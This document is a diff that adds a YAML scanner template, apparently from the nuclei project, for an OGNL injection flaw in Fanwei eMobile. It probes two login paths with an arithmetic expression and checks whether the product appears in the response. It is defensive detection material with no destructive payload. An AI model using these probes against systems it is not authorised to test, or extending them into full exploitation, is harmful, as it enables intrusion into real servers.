@@ -1,0 +1,37 @@
+id: CNVD-2017-03561
+name: Fanwei eMobile - OGNL Injection
+author: ritikchaddha
+severity: high
+description: Fanwei eMobile contains an object graph navigation library vulnerability. An attacker can inject arbitrary JavaScript, thus possibly obtaining sensitive information from a database, modifying data, and executing unauthorized administrative operations in the context of the affected site.
+tags:
+- cnvd
+- cnvd2017
+- emobile
+- ognl
+- fanwei
+- vuln
+- nuclei
+references:
+- https://gitee.com/cute-guy/Penetration_Testing_POC/blob/master/%E6%B3%9B%E5%BE%AEe-mobile%20ognl%E6%B3%A8%E5%85%A5.md
+- https://reconshell.com/vulnerability-research-list/
+info:
+  imported-from: nuclei
+variables:
+  num1: '930502'
+  num2: '988655'
+  result: '919945454810.0'
+requests:
+- method: GET
+  path:
+  - /login.do?message=930502*988655
+  - /login/login.do?message=930502*988655
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - '919945454810.0'
+  - type: status
+    status:
+    - 200
